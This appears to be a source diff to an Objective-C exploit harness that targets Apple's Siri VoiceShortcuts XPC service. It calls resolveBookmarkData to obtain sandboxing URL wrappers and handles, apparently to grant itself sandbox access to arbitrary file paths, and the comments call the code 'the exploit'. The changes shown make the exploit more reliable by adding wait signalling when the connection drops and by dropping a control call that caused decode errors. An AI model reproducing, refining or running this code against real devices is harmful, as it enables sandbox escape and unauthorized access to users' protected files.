@@ -75,6 +75,34 @@ static id gConn = nil;
 static id<HDVoiceShortcuts> gProxy = nil;
 static _Atomic BOOL gConnDead = NO;
 
+static NSLock *HdWaitLock(void) {
+    static NSLock *l;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ l = [NSLock new]; });
+    return l;
+}
+static dispatch_semaphore_t gActiveWaitSem = nil;
+
+static void HdBeginWait(dispatch_semaphore_t sem) {
+    NSLock *l = HdWaitLock();
+    [l lock];
+    gActiveWaitSem = sem;
+    [l unlock];
+}
+static void HdEndWait(dispatch_semaphore_t sem) {
+    NSLock *l = HdWaitLock();
+    [l lock];
+    if (gActiveWaitSem == sem) gActiveWaitSem = nil;
+    [l unlock];
+}
+static void HdSignalActiveWait(void) {
+    NSLock *l = HdWaitLock();
+    [l lock];
+    dispatch_semaphore_t sem = gActiveWaitSem;
+    [l unlock];
+    if (sem) dispatch_semaphore_signal(sem);
+}
+
 void hd_set_logger(void (^log)(NSString *line)) { gLog = [log copy]; }
 
 static void L(NSString *fmt, ...) {
@@ -343,52 +371,27 @@ NSDictionary *hd_connect(void) {
     L(real ? @"interface built from REAL VCVoiceShortcutManagerXPCInterface"
            : @"WARNING: real protocol absent, using local declaration");
     [gConn setRemoteObjectInterface:iface];
-    [gConn setInterruptionHandler:^{ L(@"!! INTERRUPTED"); atomic_store(&gConnDead, YES); }];
-    [gConn setInvalidationHandler:^{ L(@"!! INVALIDATED"); atomic_store(&gConnDead, YES); }];
+    [gConn setInterruptionHandler:^{ L(@"!! INTERRUPTED"); atomic_store(&gConnDead, YES); HdSignalActiveWait(); }];
+    [gConn setInvalidationHandler:^{ L(@"!! INVALIDATED"); atomic_store(&gConnDead, YES); HdSignalActiveWait(); }];
     [gConn resume];
     L(@"xpc_connect com.apple.siri.VoiceShortcuts.xpc -> resumed");
 
-    __block NSNumber *count = nil;
-    __block NSString *cerr = nil;
-    __block BOOL transportError = NO;
-    __block NSString *transportMessage = nil;
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
     gProxy = [gConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
         L(@"proxy error: %@ %ld %@", e.domain, (long)e.code, e.localizedDescription);
-        transportError = YES;
-        transportMessage = [NSString stringWithFormat:@"%@ %ld %@", e.domain, (long)e.code, e.localizedDescription ?: @""];
-        dispatch_semaphore_signal(sem);
+        atomic_store(&gConnDead, YES);
+        HdSignalActiveWait();
     }];
 
-    // Harness control first. A transport error means the connection is unusable;
-    // a mere timeout from getVoiceShortcuts is logged but resolveBookmarkData is
-    // still attempted (it is the only method the exploit needs).
-    [gProxy getVoiceShortcutsWithCompletion:^(NSArray *shortcuts, NSError *error) {
-        if (shortcuts) count = @(shortcuts.count);
-        if (error) cerr = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
-        dispatch_semaphore_signal(sem);
-    }];
-    BOOL nodeadline = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 6 * NSEC_PER_SEC)) != 0;
-    if (transportError) {
-        L(@"CONTROL transport error: %@", transportMessage ?: @"?");
-        atomic_store(&gConnDead, YES);
-        [lock unlock];
-        return @{ @"ok": @NO, @"protocolReal": @(real != nil),
-                  @"control": @"transport error",
-                  @"error": transportMessage ?: @"XPC transport error" };
-    }
-    if (nodeadline) {
-        L(@"CONTROL getVoiceShortcuts -> NO REPLY within 6s (continuing with resolveBookmarkData)");
-        [lock unlock];
-        return @{ @"ok": @YES, @"protocolReal": @(real != nil),
-                  @"control": @"no reply (continuing)",
-                  @"shortcutCount": @(-1) };
-    }
-    L(@"CONTROL getVoiceShortcuts -> count=%@ error=%@", count ?: @"nil", cerr ?: @"none");
+    // Do NOT call getVoiceShortcutsWithCompletion as a control: on devices with
+    // shortcuts, its reply contains VCVoiceShortcut objects that the generic
+    // NSXPCInterface cannot decode, producing NSCocoaErrorDomain 4101
+    // (NSXPCConnectionReplyInvalid) even though the connection is healthy.
+    // resolveBookmarkData is the only method this exploit needs.
     [lock unlock];
+    L(@"xpc_connect ready (skipping getVoiceShortcuts control)");
     return @{ @"ok": @YES, @"protocolReal": @(real != nil),
-              @"control": count ? [NSString stringWithFormat:@"%@ shortcuts", count] : (cerr ?: @"replied"),
-              @"shortcutCount": count ?: @(-1) };
+              @"control": @"skipped",
+              @"shortcutCount": @(-1) };
 }
 
 NSDictionary *hd_grant(NSString *path) {
@@ -435,6 +438,7 @@ NSDictionary *hd_grant(NSString *path) {
     __block NSString *xerr = nil;
     __block NSString *wrapperClass = nil;
     dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    HdBeginWait(sem);
     [gProxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *bookmark, NSError *error) {
         id wo = (id)w;
         if (wo) {
@@ -449,7 +453,9 @@ NSDictionary *hd_grant(NSString *path) {
         if (error) xerr = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
         dispatch_semaphore_signal(sem);
     }];
-    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0) {
+    BOOL gotReply = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) == 0;
+    HdEndWait(sem);
+    if (!gotReply) {
         L(@"  resolveBookmarkData -> NO REPLY within 8s");
         return @{ @"ok": @NO, @"stage": @"timeout", @"tokenClass": @"none",
                   @"tokenBytes": @0, @"handle": @(-1), @"before": before, @"after": before,
@@ -1346,13 +1352,16 @@ static NSDictionary *ResolveBookmarkCollectHandles(NSData *bm, NSTimeInterval ti
     __block id wrapper = nil;
     __block NSError *replyError = nil;
     dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    HdBeginWait(sem);
     [gProxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *b, NSError *e) {
         wrapper = w;
         replyError = e;
         dispatch_semaphore_signal(sem);
     }];
-    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW,
-            (int64_t)(timeout * NSEC_PER_SEC))) != 0) {
+    BOOL gotReply = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW,
+            (int64_t)(timeout * NSEC_PER_SEC))) == 0;
+    HdEndWait(sem);
+    if (!gotReply) {
         return @{ @"ok": @NO, @"error": @"resolveBookmarkData timeout" };
     }
     if (!wrapper) {
